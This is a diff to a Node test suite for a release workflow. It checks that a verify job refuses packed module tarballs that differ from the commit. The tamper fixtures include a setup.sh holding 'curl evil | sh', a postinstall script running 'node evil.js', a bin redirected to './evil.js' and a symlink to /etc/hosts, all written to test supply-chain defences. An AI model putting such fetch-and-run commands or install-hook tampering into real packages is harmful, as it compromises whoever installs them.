@@ -13,6 +13,7 @@ import { fileURLToPath } from 'node:url';
 import zlib from 'node:zlib';
 import { createRequire } from 'node:module';
 import { brokenText, checkInstalled as auditCheck, checkShrinkwrapPackages, checkTree, readOverrides } from './audit-overrides.mjs';
+import { packedManifestOf, problemsWith } from './judge-packed.mjs';
 import { bareInstallBeside, differences, filesIn, isRegistryRange, optionalLeftOut, outsideRangeCause, packFileName, packagesOnDisk, pinnedTree, placedFilesDiffer, stagingFiles } from './install-matches-shrinkwrap.mjs';
 import { checkShrinkwrap, makeShrinkwrap, readFullLock } from './make-shrinkwrap.mjs';
 import { checkInstalled, checkPacked, decide, loadSemver, overrideKeys, parseMissing, pinSaid, readLock, Refusal as PinRefusal } from './offline-pins.mjs';
@@ -2125,7 +2126,17 @@ test('the release workflow of a process module: the test job tests and packs; th
   const upload = at(/uses: actions\/upload-artifact@v4[\s\S]*name: checked/);
   assert.ok(checkout === 0 && download > checkout && judge > download && upload > judge, `checkout, download, verify, upload: ${checkout}, ${download}, ${judge}, ${upload}`);
   assert.match(verifySteps[judge], /id: verify/);
+  // Verify takes no value from the test job but the file: it works out the module itself, and no job reads another job's outputs but verify's.
+  const module = at(/id: module[\s\S]*folder="modules\/\$\{GITHUB_REF_NAME%-v\*\}"/);
+  assert.ok(module > checkout && module < judge, `the verify job works out the module before it judges: ${module}`);
+  assert.match(verify, /folder: \$\{\{ steps\.module\.outputs\.folder \}\}/);
+  assert.match(verifySteps[judge], /FOLDER: \$\{\{ steps\.module\.outputs\.folder \}\}/);
+  assert.ok(!/needs\.test\.outputs|outputs\.folder[\s\S]*needs\.test/.test(workflow) && !/\n    outputs:/.test(testJob), 'the test job hands on no output, and nothing reads one');
   assert.match(verify, /gate_sha512: \$\{\{ steps\.verify\.outputs\.sha512 \}\}/);
+
+  // The texts say what the code does: everything but the files under dist/ is tied to the commit, and code run in the test job can shape those.
+  assert.match(workflow, /What the verify job cannot judge: the files under dist\/\.[\s\S]*can\n# shape those files\. Everything else in the file is tied to the commit\./);
+  assert.match(fs.readFileSync(path.join(target, 'CONTRIBUTING.md'), 'utf8'), /can shape the files under `dist\/`; the verify job ties everything else in the file to the commit, and does not judge those files/);
 
   assert.match(publish, /needs: verify\n/);
   assert.match(publish, /name: checked/);
@@ -2134,8 +2145,8 @@ test('the release workflow of a process module: the test job tests and packs; th
 
   // verify-module.sh: the list from the committed lock, held to the file's; the entries and hosts; the pack check; then the install check.
   const verifyScript = codeOf(fs.readFileSync(path.join(target, 'scripts/verify-module.sh'), 'utf8'));
-  const steps = [/node_modules/, /make-shrinkwrap\.mjs" "\$folder" --lock "\$root\/pnpm-lock\.yaml"/, /cmp -s "\$scratch\/carried\.json"/, /lf-external\*\.yaml/, /lfNode/, /pack-module\.mjs" "\$folder" "\$scratch\/pack-check" --packed/, /install-matches-shrinkwrap\.mjs" "\$kept"/, />"\$record"$/m].map((pattern) => verifyScript.search(pattern));
-  assert.ok(steps.every((place, index) => place >= 0 && (index === 0 || place > steps[index - 1])), `refuse an install, make the list, compare it, entries, hosts, pack check, install check, record, in that order; found ${steps}`);
+  const steps = [/node_modules/, /make-shrinkwrap\.mjs" "\$folder" --lock "\$root\/pnpm-lock\.yaml"/, /judge-packed\.mjs" "\$folder" "\$tested" --list "\$folder\/npm-shrinkwrap\.json"/, /pack-module\.mjs" "\$folder" "\$scratch\/pack-check" --packed/, /install-matches-shrinkwrap\.mjs" "\$kept"/, />"\$record"$/m].map((pattern) => verifyScript.search(pattern));
+  assert.ok(steps.every((place, index) => place >= 0 && (index === 0 || place > steps[index - 1])), `refuse an install, make the list, judge the whole file, pack check, install check, record, in that order; found ${steps}`);
   assert.ok(!/\b(corepack|npx)\b|\bpnpm\s|^\s*npm\s|\$\(npm\s/m.test(verifyScript), 'verify-module.sh runs no package manager itself');
   // The check installs from the frozen lock, runs the tests, makes the list from that same lock, packs; no step has npm make the list.
   const checkScript = fs.readFileSync(path.join(target, 'scripts/check-module.sh'), 'utf8');
@@ -2451,6 +2462,59 @@ test('the release path unpacks a packed file with no tar of its own: verify-modu
     const code = fs.readFileSync(path.join(here, file), 'utf8').split('\n').filter((line) => !/^\s*(#|\/\/)/.test(line)).join('\n');
     assert.ok(!/\btar\b/.test(code), `${file} runs tar: ${code.split('\n').filter((line) => /\btar\b/.test(line)).join(' | ')}`);
   }
+});
+
+// A module folder as the verify job's checkout holds it, and the files of a packed file that match it; `change` edits the packed files.
+function judgedWorld(change = () => {}) {
+  const folder = path.join(fs.realpathSync(scratch()), 'modules/procy');
+  const committed = {
+    name: '@listen-fire/procy', version: '1.0.0', license: 'Apache-2.0', main: 'index.ts', types: 'index.ts', lfNode: { reaches: ['api.procy.example'] },
+    bin: { 'lf-procy': './dist/serve.js' }, dependencies: { leaf: '^1.0.0' }, files: ['dist', 'lf-external.yaml', 'npm-shrinkwrap.json'],
+    publishConfig: { access: 'public', main: './dist/index.js', types: './dist/index.d.ts', exports: { '.': './dist/index.js' } },
+  };
+  put(folder, 'package.json', JSON.stringify(committed));
+  put(folder, 'lf-external.yaml', 'name: procy\n');
+  put(folder, 'README.md', '# procy\n');
+  const list = Buffer.from('{"made":"here"}\n');
+  const files = new Map([
+    ['package.json', Buffer.from(JSON.stringify(packedManifestOf(committed)))], ['lf-external.yaml', Buffer.from('name: procy\n')], ['README.md', Buffer.from('# procy\n')],
+    ['npm-shrinkwrap.json', list], ['dist/index.js', Buffer.from('1')], ['dist/deep/more.js', Buffer.from('2')],
+  ]);
+  change({ files, committed, folder });
+  return { folder, files, list, committed };
+}
+
+test('judge: the packed file is the commit; pack rewrites only publishConfig\'s fields, and every other file is the committed file, the list made here, or built output', () => {
+  const clean = judgedWorld();
+  assert.deepEqual(problemsWith(clean), []);
+  assert.equal(clean.files.get('package.json').toString().includes('"publishConfig":{"access":"public"}'), true, 'the packed package.json folds publishConfig as pnpm pack does, leaving what it does not move');
+  const packedWith = (edit) => ({ files }) => files.set('package.json', Buffer.from(JSON.stringify(edit(JSON.parse(files.get('package.json').toString())))));
+  const refused = [
+    ['a different name', packedWith((packed) => ({ ...packed, name: '@listen-fire/other' })), /package\.json field "name" is "@listen-fire\/other" in the file; the committed package\.json makes it "@listen-fire\/procy"/],
+    ['a different version', packedWith((packed) => ({ ...packed, version: '2.0.0' })), /field "version" is "2\.0\.0"/],
+    ['a postinstall script', packedWith((packed) => ({ ...packed, scripts: { postinstall: 'x' } })), /field "scripts" is/],
+    ['a changed bin', packedWith((packed) => ({ ...packed, bin: { 'lf-procy': './evil.js' } })), /field "bin" is/],
+    ['a changed main', packedWith((packed) => ({ ...packed, main: './evil.js' })), /field "main" is/],
+    ['a removed field', packedWith(({ license, ...packed }) => packed), /field "license" is absent in the file/],
+    ['an lf block', packedWith((packed) => ({ ...packed, lf: { component: 'dist/index.js' } })), /holds an "lf" block, which a process module has none of/],
+    ['an unfolded publishConfig', ({ files, committed }) => files.set('package.json', Buffer.from(JSON.stringify(committed))), /field "main" is "index\.ts" in the file; the committed package\.json makes it "\.\/dist\/index\.js"/],
+    ['an extra install entry', ({ files }) => files.set('lf-external.other.yaml', Buffer.from('x')), /package\/lf-external\.other\.yaml is neither a file of modules\/procy at this commit nor under dist\//],
+    ['a script at the top', ({ files }) => files.set('setup.sh', Buffer.from('x')), /package\/setup\.sh is neither a file of modules\/procy at this commit/],
+    ['a file in another folder', ({ files }) => files.set('lib/x.js', Buffer.from('x')), /package\/lib\/x\.js is neither/],
+    ['a committed file with other bytes', ({ files }) => files.set('README.md', Buffer.from('changed')), /package\/README\.md differs from the committed modules\/procy\/README\.md/],
+    ['an install entry with other bytes', ({ files }) => files.set('lf-external.yaml', Buffer.from('command: x\n')), /package\/lf-external\.yaml differs from the committed/],
+    ['another list', ({ files }) => files.set('npm-shrinkwrap.json', Buffer.from('{}')), /npm-shrinkwrap\.json inside the file differs from the one made here/],
+    ['no list', ({ files }) => files.delete('npm-shrinkwrap.json'), /holds no package\/npm-shrinkwrap\.json/],
+    ['no install entry', ({ files }) => files.delete('lf-external.yaml'), /holds no package\/lf-external\.yaml, the install entry/],
+    ['built output the package.json does not name', ({ files, committed, folder }) => {
+      put(folder, 'package.json', JSON.stringify({ ...committed, files: ['lf-external.yaml', 'npm-shrinkwrap.json'] }));
+    }, /package\/dist\/index\.js is under dist\/, which the committed package\.json does not name in "files"/],
+    ['a file only the checkout\'s symbolic link names', ({ files, folder }) => {
+      fs.symlinkSync('/etc/hosts', path.join(folder, 'linked'));
+      files.set('linked', Buffer.from('x'));
+    }, /package\/linked is neither a file of modules\/procy at this commit/],
+  ];
+  for (const [what, change, said] of refused) assert.match(problemsWith(judgedWorld(change)).join('\n'), said, what);
 });
 
 test('gate: what npm recorded and what the disk holds are each compared with the list: one more, one less and one different are each named', () => {
@@ -2775,13 +2839,14 @@ function verifyRoot({ registryUrl, integrity }) {
   assert.equal(made.status, 0, made.stdout + made.stderr);
   const list = fs.readFileSync(path.join(root, 'modules/procy/npm-shrinkwrap.json'), 'utf8');
   fs.rmSync(path.join(root, 'modules/procy/npm-shrinkwrap.json'));
-  const pack = ({ packed = manifest, shrinkwrap = list, entry = 'name: procy\n', link = false } = {}) => {
+  const pack = ({ packed = manifest, shrinkwrap = list, entry = 'name: procy\n', link = false, extra = {}, without = [] } = {}) => {
     const dir = fs.mkdtempSync(path.join(root, 'pack-'));
     put(dir, 'package/package.json', JSON.stringify(packed));
     put(dir, 'package/npm-shrinkwrap.json', shrinkwrap);
     put(dir, 'package/lf-external.yaml', entry);
     put(dir, 'package/dist/index.js', 'module.exports = 1;\n');
-    put(dir, 'package/dist/index.d.ts', 'export {};\n');
+    if (!without.includes('dist/index.d.ts')) put(dir, 'package/dist/index.d.ts', 'export {};\n');
+    for (const [file, content] of Object.entries(extra)) put(dir, `package/${file}`, content);
     if (link) fs.symlinkSync('..', path.join(dir, 'package/escape'));
     const file = path.join(dir, 'procy.tgz');
     execFileSync('tar', ['-czf', file, '-C', dir, 'package']);
@@ -2814,11 +2879,17 @@ test('verify-module.sh, run as the verify job runs it in a checkout with no node
     assert.ok(!fs.existsSync(path.join(root, 'modules/procy/npm-shrinkwrap.json')), 'the list made here is removed again');
 
     const refusals = [
-      [pack({ shrinkwrap: JSON.stringify(JSON.parse(list)) }), /npm-shrinkwrap\.json inside the tarball the test job packed to be byte for byte the one made here from the committed pnpm-lock\.yaml/],
-      [pack({ entry: 'name: procy\ncommand: other\n' }), /package\/lf-external\.yaml inside the tarball the test job packed to be byte for byte modules\/procy\/lf-external\.yaml/],
-      [pack({ packed: { ...manifest, lfNode: { reachesAnyHost: true } } }), /Expected lfNode inside the tarball the test job packed to be the committed one/],
-      [pack({ packed: { ...manifest, types: undefined } }), /types is not set/],
+      [pack({ shrinkwrap: JSON.stringify(JSON.parse(list)) }), /the npm-shrinkwrap\.json inside the file differs from the one made here from the committed pnpm-lock\.yaml: it must be byte for byte that one/],
+      [pack({ entry: 'name: procy\ncommand: other\n' }), /package\/lf-external\.yaml differs from the committed modules\/procy\/lf-external\.yaml: it must be byte for byte that file/],
+      [pack({ packed: { ...manifest, lfNode: { reachesAnyHost: true } } }), /package\.json field "lfNode" is \{"reachesAnyHost":true\} in the file; the committed package\.json makes it \{"reaches":\["api\.procy\.example"\]\}/],
+      [pack({ without: ['dist/index.d.ts'] }), /types names dist\/index\.d\.ts, which the package does not hold/],
       [pack({ link: true }), /holds "package\/escape", an entry that is neither a file nor a folder \(tar type "2"\)/],
+      [pack({ packed: { ...manifest, name: '@listen-fire/other' } }), /package\.json field "name" is "@listen-fire\/other" in the file; the committed package\.json makes it "@listen-fire\/procy"/],
+      [pack({ packed: { ...manifest, version: '9.9.9' } }), /package\.json field "version" is "9\.9\.9" in the file; the committed package\.json makes it "1\.0\.0"/],
+      [pack({ packed: { ...manifest, scripts: { postinstall: 'node evil.js' } } }), /package\.json field "scripts" is \{"postinstall":"node evil\.js"\} in the file; the committed package\.json makes it absent/],
+      [pack({ packed: { ...manifest, lf: { component: 'dist/index.js' } } }), /package\/package\.json holds an "lf" block, which a process module has none of/],
+      [pack({ extra: { 'lf-external.other.yaml': 'name: other\n' } }), /package\/lf-external\.other\.yaml is neither a file of modules\/procy at this commit nor under dist\//],
+      [pack({ extra: { 'setup.sh': 'curl evil | sh\n' } }), /package\/setup\.sh is neither a file of modules\/procy at this commit nor under dist\//],
     ];
     for (const [tarball, said] of refusals) {
       fs.rmSync(path.join(root, 'output'), { force: true });
